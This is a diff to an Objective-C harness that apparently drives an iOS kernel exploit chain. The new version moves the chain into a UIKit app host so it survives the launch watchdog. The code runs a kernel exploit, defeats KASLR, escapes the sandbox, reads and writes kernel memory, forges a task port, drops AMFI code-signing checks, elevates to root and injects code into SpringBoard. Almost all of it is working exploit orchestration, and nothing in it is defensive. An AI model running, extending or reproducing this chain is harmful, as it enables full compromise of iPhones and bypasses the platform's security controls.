@@ -1,24 +1,30 @@
 //
-//  main.m — KXP bring-up harness
+//  main.m — KXP bring-up harness (UIKit host)
 //
 //  Runs each primitive in order and prints a PASS/FAIL table. Run this before
 //  wiring KXP into VantaHUD: every later capability (injection, global touch,
 //  codesign bypass) depends on the stages below being green.
 //
+//  The harness is a real UIApplication host: a bare main() that keeps running
+//  is SIGKILLed by the FrontBoard process-launch watchdog after 20.00 s
+//  (0x8BADF00D, kxp-2026-11-30-051425.ips). That kill tore the corrupted
+//  socket down in the middle of the chain. Finishing launch first moves the
+//  kernel work to a background queue and keeps the task alive indefinitely.
+//
 //  Usage:
-//      kxp                      # safe stages only
+//      kxp                      # safe stages only (process stays alive)
 //      kxp --pid 244            # + cross-process read demo on pid
 //      kxp --danger             # + kcall gadget probe (panic risk)
 //      kxp --survive            # stop after sandbox escape and hold the task
 //                               #   alive (post-SBX survival probe)
-//      kxp --sbx-exit           # stop after sandbox escape and return
+//      kxp --sbx-exit           # exit(0) right after sandbox escape
 //                               #   (exit/teardown probe)
-//      kxp --no-sbx             # stop before sandbox escape and return
-//                               #   (control: exit without SBX writes)
+//      kxp --no-sbx             # stop before sandbox escape (control)
 //
 
 #import <Foundation/Foundation.h>
 #import <UIKit/UIKit.h>
+#include <dispatch/dispatch.h>
 #include <stdio.h>
 #include <stdarg.h>
 #include <string.h>
@@ -47,6 +53,15 @@ typedef struct {
 static kxp_stage g_stages[16];
 static int       g_nstage = 0;
 
+/* parsed launch arguments (globals so the app delegate can start the chain
+ * from its own queue) */
+static bool        g_danger;
+static pid_t       g_demo_pid = -1;
+static const char *g_hud_path;
+static bool        g_survive;
+static bool        g_sbx_exit;
+static bool        g_no_sbx;
+
 static void stage_add(const char *name, int rc) {
     kxp_stage *s = &g_stages[g_nstage++];
     s->name = name;
@@ -64,10 +79,9 @@ static void stage_note(const char *fmt, ...) {
     va_end(ap);
 }
 
-/* NO-OP during the fragile post-exploit window: a filesystem write right after
- * the socket-PCB corruption trips a kernel panic before sandbox escape. The
- * stage table stays in memory; stderr (DVT --stream) is the live channel, and
- * stage_flush() persists it to disk once filesystem I/O is safe. */
+/* NO-OP during the fragile post-exploit window: keep the stage table in
+ * memory until the filesystem is trusted again; stderr (DVT --stream) is the
+ * live channel. */
 static void stage_sync(void) {
     /* intentionally empty */
 }
@@ -92,253 +106,300 @@ static void stage_flush(void) {
                error:nil];
 }
 
-int main(int argc, char **argv) {
-    @autoreleasepool {
-        bool danger = false;
-        bool survive = false;
-        bool sbx_exit = false;
-        bool no_sbx = false;
-        pid_t demo_pid = -1;
-        const char *hud_path = NULL;
-        for (int i = 1; i < argc; i++) {
-            if (!strcmp(argv[i], "--danger")) danger = true;
-            else if (!strcmp(argv[i], "--survive")) survive = true;
-            else if (!strcmp(argv[i], "--sbx-exit")) sbx_exit = true;
-            else if (!strcmp(argv[i], "--no-sbx")) no_sbx = true;
-            else if (!strcmp(argv[i], "--pid") && i + 1 < argc) demo_pid = atoi(argv[++i]);
-            else if (!strcmp(argv[i], "--hud") && i + 1 < argc) hud_path = argv[++i];
+static void stage_mirror(void) {
+    NSMutableString *log = [NSMutableString string];
+    [log appendFormat:@"KXP on %@ / iOS %@\n",
+                       [[UIDevice currentDevice] model],
+                       [[UIDevice currentDevice] systemVersion]];
+    int fails = 0;
+    for (int i = 0; i < g_nstage; i++) {
+        if (g_stages[i].rc != 0) fails++;
+        printf("[%s] %-34s %s\n",
+               g_stages[i].rc == 0 ? "PASS" : "FAIL",
+               g_stages[i].name, g_stages[i].note);
+        [log appendFormat:@"[%s] %s %s\n",
+                           g_stages[i].rc == 0 ? "PASS" : "FAIL",
+                           g_stages[i].name, g_stages[i].note];
+    }
+    printf("\n%d/%d stages passed\n", g_nstage - fails, g_nstage);
+    [log appendFormat:@"%d/%d stages passed\n", g_nstage - fails, g_nstage];
+
+    NSString *dir = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents"];
+    [[NSFileManager defaultManager] createDirectoryAtPath:dir
+                               withIntermediateDirectories:YES
+                                                attributes:nil
+                                                     error:nil];
+    [log writeToFile:[dir stringByAppendingPathComponent:@"kxp_stage.log"]
+          atomically:NO
+            encoding:NSUTF8StringEncoding
+               error:nil];
+}
+
+/*  The whole primitive chain. Runs on a background queue after UIKit has
+ *  finished launching, so no launch watchdog is armed against it. */
+static int kxp_run_chain(void) {
+    int rc;
+
+    printf("===== KXP bring-up =====\n");
+    printf("device: %s  iOS: %s  PAC: %d  A18+: %d\n",
+           [[[UIDevice currentDevice] model] UTF8String],
+           [[[UIDevice currentDevice] systemVersion] UTF8String],
+           gIsPACSupported, gIsA18Above);
+
+    /* ---- 1. exploit / KASLR ---- */
+    rc = kxp_bootstrap();
+    stage_add("bootstrap (DarkSword)", rc);
+    if (rc != KXP_OK) {
+        stage_note("%s", kxp_last_error());
+        goto report;
+    }
+    stage_note("kbase=0x%llx slide=0x%llx",
+               kxp_kbase(), (uint64_t)(int64_t)kxp_kslide());
+    stage_sync();
+
+    /* Real values are only valid after offsets_init() ran inside the
+     * exploit. The header print above shows the pre-init default (0). */
+    fprintf(stderr,
+            "[KXP] env: t1sz_boot=0x%llx pac_mask=0x%llx PAC=%d A18+=%d\n",
+            t1sz_boot, pac_mask, gIsPACSupported, gIsA18Above);
+    fflush(stderr);
+
+    /* ---- 2. proc_self (the only lookup the reference needs before SBX) ---- */
+    {
+        uint64_t self = kxp_proc_self();
+        rc = (self != 0) ? 0 : -1;
+        stage_add("proc_self", rc);
+        stage_note("proc=0x%llx pid=%d", self, kxp_proc_pid(self));
+    }
+
+    if (g_no_sbx) {
+        fprintf(stderr, "[KXP] no-sbx: control stop after proc_self\n");
+        fflush(stderr);
+        goto report;
+    }
+
+    /* ---- 3. sandbox escape — THE FOUNDATION (opa334 reference path) ----
+     * Runs immediately after proc_self with NO filesystem I/O in between:
+     * a disk write while the socket PCB is corrupted panics the kernel. */
+    {
+        rc = kxp_escape_sandbox();
+        stage_add("sandbox escape", rc);
+        /* sandbox_escape() already self-verifies via /var/mobile/.sbx_test;
+         * avoid an extra create/unlink in the fragile window */
+        stage_note("verified inside sandbox_escape");
+    }
+
+    /* Survival probe: after SBX the only kernel state change is the SBX
+     * patch set. Anything that follows (file I/O, kwrite roundtrip, task
+     * port splice, process exit) is a separate variable. Hold the task
+     * alive with stderr-only heartbeats so a delayed zone-bound panic can be
+     * attributed to either the SBX writes themselves or to a later step. */
+    if (g_survive) {
+        fprintf(stderr, "[KXP] HOLD: post-sbx hold start pid=%d\n", getpid());
+        fflush(stderr);
+        for (int t = 2;; t += 2) {
+            sleep(2);
+            fprintf(stderr, "[KXP] HOLD alive t=%ds\n", t);
+            fflush(stderr);
         }
+    }
 
-        printf("===== KXP bring-up =====\n");
-        printf("device: %s  iOS: %s  PAC: %d  A18+: %d\n",
-               [[[UIDevice currentDevice] model] UTF8String],
-               [[[UIDevice currentDevice] systemVersion] UTF8String],
-               gIsPACSupported, gIsA18Above);
+    if (g_sbx_exit) {
+        fprintf(stderr, "[KXP] sbx-exit: exit(0) immediately after SBX\n");
+        fflush(stderr);
+        exit(0);
+    }
 
-        /* ---- 1. exploit / KASLR ---- */
-        int rc = kxp_bootstrap();
-        stage_add("bootstrap (DarkSword)", rc);
-        if (rc != KXP_OK) {
-            stage_note("%s", kxp_last_error());
+    /* Filesystem I/O is safe now: persist progress before the riskier
+     * task-port / list-walk stages. */
+    usleep(300 * 1000);
+    fprintf(stderr, "[KXP] post-sbx: sandbox escaped, entering kread sanity\n");
+    fflush(stderr);
+
+    /* ---- 4. kread sanity ---- */
+    {
+        uint64_t magic = kxp_kread64(kxp_kbase());
+        fprintf(stderr, "[KXP] post-sbx: kread64(kbase)=0x%llx\n", magic);
+        fflush(stderr);
+        rc = (magic == 0x100000cfeedfacfULL) ? 0 : -1;
+        stage_add("kread64(kbase)==MH_MAGIC", rc);
+        stage_note("0x%llx", magic);
+    }
+
+    /* ---- 5. kwrite roundtrip on a writable kernel field ---- */
+    {
+        uint64_t pcb = controlSocketPcb;
+        uint32_t chk = kxp_kread32(pcb + off_inpcb_inp_depend6_inp6_chksum);
+        kxp_kwrite32(pcb + off_inpcb_inp_depend6_inp6_chksum, chk);
+        uint32_t back = kxp_kread32(pcb + off_inpcb_inp_depend6_inp6_chksum);
+        rc = (back == chk) ? 0 : -1;
+        stage_add("kwrite32 roundtrip", rc);
+        stage_note("pcb+chksum 0x%x", back);
+    }
+    stage_flush();
+
+    /* ---- 6. task_self (gated; the chain that panicked pre-reorder) ---- */
+    {
+        uint64_t task = kxp_task_self();
+        rc = (task != 0) ? 0 : -1;
+        stage_add("task_self", rc);
+        stage_note("task=0x%llx", task);
+    }
+    stage_flush();
+
+    /* ---- 7. task-port splice self-test (fail-closed) ---- */
+    {
+        volatile uint64_t probe = 0x4b58505f5441534bULL;   /* "KXP_TASK" */
+        uint64_t got = 0;
+        int trc = kxp_proc_read(getpid(), (uint64_t)&probe, &got, sizeof(got));
+        rc = (trc == 0 && got == probe) ? 0 : -1;
+        stage_add("forged task port self-test", rc);
+        stage_note("read back 0x%llx (want 0x4b58505f5441534b)", got);
+        if (rc != 0) {
+            /* splice unusable: stop before it touches any other process */
+            stage_note("splice rejected; refusing cross-proc ops");
+            stage_flush();
             goto report;
         }
-        stage_note("kbase=0x%llx slide=0x%llx",
-                   kxp_kbase(), (uint64_t)(int64_t)kxp_kslide());
-        stage_sync();
+    }
+    stage_flush();
 
-        /* Real values are only valid after offsets_init() ran inside the
-         * exploit. The header print above shows the pre-init default (0). */
-        fprintf(stderr,
-                "[KXP] env: t1sz_boot=0x%llx pac_mask=0x%llx PAC=%d A18+=%d\n",
-                t1sz_boot, pac_mask, gIsPACSupported, gIsA18Above);
-        fflush(stderr);
+    /* ---- 8. cross-process read (optional) ---- */
+    if (g_demo_pid > 0) {
+        uint64_t tt = kxp_proc_task(kxp_proc_find(g_demo_pid));
+        uint64_t map = tt ? kxp_kread_ptr(tt + off_task_map) : 0;
+        rc = (map != 0) ? 0 : -1;
+        stage_add("cross-proc task->map", rc);
+        stage_note("pid %d task=0x%llx map=0x%llx", g_demo_pid, tt, map);
+        stage_flush();
+    }
 
-        /* ---- 2. proc_self (the only lookup the reference needs before SBX) ---- */
-        {
-            uint64_t self = kxp_proc_self();
-            rc = (self != 0) ? 0 : -1;
-            stage_add("proc_self", rc);
-            stage_note("proc=0x%llx pid=%d", self, kxp_proc_pid(self));
-        }
+    /* ---- 9. AMFI per-cred policy ---- */
+    {
+        int dropped = kxp_amfi_allow_self();
+        stage_add("AMFI label drop", dropped >= 0 ? 0 : -1);
+        stage_note("slot dropped: %d", dropped);
+    }
+    stage_flush();
 
-        if (no_sbx) {
-            fprintf(stderr, "[KXP] no-sbx: control exit after proc_self\n");
-            fflush(stderr);
-            return 0;
-        }
+    /* ---- 10. elevate to root (launchd ucred swap — list traversal) ---- */
+    {
+        kxp_elevate_root();
+        rc = (getuid() == 0) ? 0 : -1;
+        stage_add("elevate to uid 0", rc);
+        stage_note("uid=%d", getuid());
+    }
+    stage_flush();
 
-        /* ---- 3. sandbox escape — THE FOUNDATION (opa334 reference path) ----
-         * Runs immediately after proc_self with NO filesystem I/O in between:
-         * a disk write while the socket PCB is corrupted panics the kernel. */
-        {
-            rc = kxp_escape_sandbox();
-            stage_add("sandbox escape", rc);
-            /* sandbox_escape() already self-verifies via /var/mobile/.sbx_test;
-             * avoid an extra create/unlink in the fragile window */
-            stage_note("verified inside sandbox_escape");
-        }
+    /* ---- 11. proc walk (SpringBoard) — list traversal, runs last ---- */
+    {
+        uint64_t sb = kxp_proc_find_name("SpringBoard");
+        rc = (sb != 0) ? 0 : -1;
+        stage_add("proc walk (SpringBoard)", rc);
+        stage_note("SB=0x%llx pid=%d", sb, sb ? kxp_proc_pid(sb) : -1);
+    }
+    stage_flush();
 
-        /* Survival probe: after SBX the only kernel state change is the SBX
-         * patch set. Anything that follows (file I/O, kwrite roundtrip, task
-         * port splice, process exit) is a separate variable. Hold the task
-         * alive with stderr-only heartbeats so the 0x20-byte zone-bound panic
-         * can be attributed to either the SBX writes themselves or to a
-         * later teardown path. */
-        if (survive) {
-            fprintf(stderr, "[KXP] HOLD: post-sbx hold start pid=%d\n", getpid());
-            fflush(stderr);
-            for (int t = 2;; t += 2) {
-                sleep(2);
-                fprintf(stderr, "[KXP] HOLD alive t=%ds\n", t);
-                fflush(stderr);
+    /* ---- 12. SpringBoard HUD injection ---- */
+    if (g_hud_path) {
+        rc = kxp_sb_inject(g_hud_path);
+        int seen = 0;
+        if (rc == 0) {
+            for (int i = 0; i < 40 && !seen; i++) {
+                if (access("/tmp/hud_sb_loaded", F_OK) == 0) seen = 1;
+                else usleep(50 * 1000);
             }
+            rc = seen ? 0 : -1;
         }
-
-        if (sbx_exit) {
-            fprintf(stderr, "[KXP] sbx-exit: returning immediately after SBX\n");
-            fflush(stderr);
-            return 0;
-        }
-
-        /* Filesystem I/O is safe now: persist progress before the riskier
-         * task-port / list-walk stages. */
-        usleep(300 * 1000);
-        fprintf(stderr, "[KXP] post-sbx: sandbox escaped, entering kread sanity\n");
-        fflush(stderr);
-
-        /* ---- 4. kread sanity ---- */
-        {
-            uint64_t magic = kxp_kread64(kxp_kbase());
-            fprintf(stderr, "[KXP] post-sbx: kread64(kbase)=0x%llx\n", magic);
-            fflush(stderr);
-            rc = (magic == 0x100000cfeedfacfULL) ? 0 : -1;
-            stage_add("kread64(kbase)==MH_MAGIC", rc);
-            stage_note("0x%llx", magic);
-        }
-
-        /* ---- 5. kwrite roundtrip on a writable kernel field ---- */
-        {
-            uint64_t pcb = controlSocketPcb;
-            uint32_t chk = kxp_kread32(pcb + off_inpcb_inp_depend6_inp6_chksum);
-            kxp_kwrite32(pcb + off_inpcb_inp_depend6_inp6_chksum, chk);
-            uint32_t back = kxp_kread32(pcb + off_inpcb_inp_depend6_inp6_chksum);
-            rc = (back == chk) ? 0 : -1;
-            stage_add("kwrite32 roundtrip", rc);
-            stage_note("pcb+chksum 0x%x", back);
-        }
+        stage_add("SpringBoard HUD inject", rc);
+        stage_note("%s marker=%s path=%s",
+                   rc == 0 ? "ok" : "fail",
+                   seen ? "present" : "missing", g_hud_path);
         stage_flush();
+    }
 
-        /* ---- 6. task_self (gated; the chain that panicked pre-reorder) ---- */
-        {
-            uint64_t task = kxp_task_self();
-            rc = (task != 0) ? 0 : -1;
-            stage_add("task_self", rc);
-            stage_note("task=0x%llx", task);
-        }
+    /* ---- 13. XPF (kernelcache symbols) ---- */
+    {
+        rc = kxp_xpf_init();
+        stage_add("XPF kernelcache init", rc);
+        stage_note("kcall gadget=0x%llx", kxp_kcall_gadget());
+    }
+    stage_flush();
+
+    /* ---- 14. kcall probe (gated) ---- */
+    if (g_danger) {
+        kxp_kcall_enable(1);
+        int avail = kxp_kcall_available();
+        stage_add("kcall compiled in", avail ? 0 : -1);
+        stage_note("available=%d gadget=0x%llx (define KXP_KCALL_VERIFIED "
+                   "after verifying arm_kernel_saved_state)", avail,
+                   kxp_kcall_gadget());
         stage_flush();
-
-        /* ---- 7. task-port splice self-test (fail-closed) ---- */
-        {
-            volatile uint64_t probe = 0x4b58505f5441534bULL;   /* "KXP_TASK" */
-            uint64_t got = 0;
-            int trc = kxp_proc_read(getpid(), (uint64_t)&probe, &got, sizeof(got));
-            rc = (trc == 0 && got == probe) ? 0 : -1;
-            stage_add("forged task port self-test", rc);
-            stage_note("read back 0x%llx (want 0x4b58505f5441534b)", got);
-            if (rc != 0) {
-                /* splice unusable: stop before it touches any other process */
-                stage_note("splice rejected; refusing cross-proc ops");
-                stage_flush();
-                goto report;
-            }
-        }
-        stage_flush();
-
-        /* ---- 8. cross-process read (optional) ---- */
-        if (demo_pid > 0) {
-            uint64_t tt = kxp_proc_task(kxp_proc_find(demo_pid));
-            uint64_t map = tt ? kxp_kread_ptr(tt + off_task_map) : 0;
-            rc = (map != 0) ? 0 : -1;
-            stage_add("cross-proc task->map", rc);
-            stage_note("pid %d task=0x%llx map=0x%llx", demo_pid, tt, map);
-            stage_flush();
-        }
-
-        /* ---- 9. AMFI per-cred policy ---- */
-        {
-            int dropped = kxp_amfi_allow_self();
-            stage_add("AMFI label drop", dropped >= 0 ? 0 : -1);
-            stage_note("slot dropped: %d", dropped);
-        }
-        stage_flush();
-
-        /* ---- 10. elevate to root (launchd ucred swap — list traversal) ---- */
-        {
-            kxp_elevate_root();
-            rc = (getuid() == 0) ? 0 : -1;
-            stage_add("elevate to uid 0", rc);
-            stage_note("uid=%d", getuid());
-        }
-        stage_flush();
-
-        /* ---- 11. proc walk (SpringBoard) — list traversal, runs last ---- */
-        {
-            uint64_t sb = kxp_proc_find_name("SpringBoard");
-            rc = (sb != 0) ? 0 : -1;
-            stage_add("proc walk (SpringBoard)", rc);
-            stage_note("SB=0x%llx pid=%d", sb, sb ? kxp_proc_pid(sb) : -1);
-        }
-        stage_flush();
-
-        /* ---- 12. SpringBoard HUD injection ---- */
-        if (hud_path) {
-            rc = kxp_sb_inject(hud_path);
-            int seen = 0;
-            if (rc == 0) {
-                for (int i = 0; i < 40 && !seen; i++) {
-                    if (access("/tmp/hud_sb_loaded", F_OK) == 0) seen = 1;
-                    else usleep(50 * 1000);
-                }
-                rc = seen ? 0 : -1;
-            }
-            stage_add("SpringBoard HUD inject", rc);
-            stage_note("%s marker=%s path=%s",
-                       rc == 0 ? "ok" : "fail",
-                       seen ? "present" : "missing", hud_path);
-            stage_flush();
-        }
-
-        /* ---- 13. XPF (kernelcache symbols) ---- */
-        {
-            rc = kxp_xpf_init();
-            stage_add("XPF kernelcache init", rc);
-            stage_note("kcall gadget=0x%llx", kxp_kcall_gadget());
-        }
-        stage_flush();
-
-        /* ---- 14. kcall probe (gated) ---- */
-        if (danger) {
-            kxp_kcall_enable(1);
-            int avail = kxp_kcall_available();
-            stage_add("kcall compiled in", avail ? 0 : -1);
-            stage_note("available=%d gadget=0x%llx (define KXP_KCALL_VERIFIED "
-                       "after verifying arm_kernel_saved_state)", avail,
-                       kxp_kcall_gadget());
-            stage_flush();
-        }
+    }
 
 report:
-        printf("\n===== result =====\n");
-        {
-            NSMutableString *log = [NSMutableString string];
-            [log appendFormat:@"KXP on %@ / iOS %@\n",
-                               [[UIDevice currentDevice] model],
-                               [[UIDevice currentDevice] systemVersion]];
-            int fails = 0;
-            for (int i = 0; i < g_nstage; i++) {
-                if (g_stages[i].rc != 0) fails++;
-                printf("[%s] %-34s %s\n",
-                       g_stages[i].rc == 0 ? "PASS" : "FAIL",
-                       g_stages[i].name, g_stages[i].note);
-                [log appendFormat:@"[%s] %s %s\n",
-                                   g_stages[i].rc == 0 ? "PASS" : "FAIL",
-                                   g_stages[i].name, g_stages[i].note];
-            }
-            printf("\n%d/%d stages passed\n", g_nstage - fails, g_nstage);
-            [log appendFormat:@"%d/%d stages passed\n", g_nstage - fails, g_nstage];
+    printf("\n===== result =====\n");
+    stage_mirror();
+    {
+        int fails = 0;
+        for (int i = 0; i < g_nstage; i++) if (g_stages[i].rc != 0) fails++;
+        fprintf(stderr, "[KXP] chain finished: %d/%d stages passed; keeping task alive\n",
+                g_nstage - fails, g_nstage);
+        fflush(stderr);
+        return fails;
+    }
+}
 
-            /* the harness runs in an app bundle where stdout is not visible:
-             * mirror the table to Documents/kxp_stage.log */
-            NSString *dir = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents"];
-            [[NSFileManager defaultManager] createDirectoryAtPath:dir
-                                       withIntermediateDirectories:YES
-                                                        attributes:nil
-                                                             error:nil];
-            [log writeToFile:[dir stringByAppendingPathComponent:@"kxp_stage.log"]
-                   atomically:YES
-                     encoding:NSUTF8StringEncoding
-                        error:nil];
-            return fails ? 1 : 0;
-        }
+@interface KXPAppDelegate : UIResponder <UIApplicationDelegate>
+@property (nonatomic, strong) UIWindow *window;
+@property (nonatomic, strong) UILabel  *label;
+@end
+
+@implementation KXPAppDelegate
+
+- (BOOL)application:(UIApplication *)application
+        didFinishLaunchingWithOptions:(NSDictionary *)launchOptions {
+    self.window = [[UIWindow alloc] initWithFrame:[[UIScreen mainScreen] bounds]];
+    UIViewController *vc = [[UIViewController alloc] init];
+    vc.view.backgroundColor = [UIColor blackColor];
+
+    UILabel *label = [[UILabel alloc] initWithFrame:CGRectInset(vc.view.bounds, 20, 80)];
+    label.numberOfLines = 0;
+    label.textColor = [UIColor greenColor];
+    label.font = [UIFont monospacedSystemFontOfSize:12 weight:UIFontWeightRegular];
+    label.text = @"KXP: running kernel chain...\n";
+    [vc.view addSubview:label];
+    self.label = label;
+
+    self.window.rootViewController = vc;
+    [self.window makeKeyAndVisible];
+
+    /* Launch is complete: the watchdog is disarmed. The exploit owns a
+     * background queue; the main run loop keeps the process and its forged
+     * kernel state alive. */
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        int fails = kxp_run_chain();
+        dispatch_async(dispatch_get_main_queue(), ^{
+            self.label.text = [NSString stringWithFormat:
+                @"KXP chain finished (%d failures).\nTask kept alive; kernel primitives live.",
+                fails];
+        });
+    });
+    return YES;
+}
+
+@end
+
+int main(int argc, char *argv[]) {
+    for (int i = 1; i < argc; i++) {
+        if (!strcmp(argv[i], "--danger")) g_danger = true;
+        else if (!strcmp(argv[i], "--survive")) g_survive = true;
+        else if (!strcmp(argv[i], "--sbx-exit")) g_sbx_exit = true;
+        else if (!strcmp(argv[i], "--no-sbx")) g_no_sbx = true;
+        else if (!strcmp(argv[i], "--pid") && i + 1 < argc) g_demo_pid = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--hud") && i + 1 < argc) g_hud_path = argv[++i];
+    }
+    @autoreleasepool {
+        return UIApplicationMain(argc, argv, nil, NSStringFromClass([KXPAppDelegate class]));
     }
 }
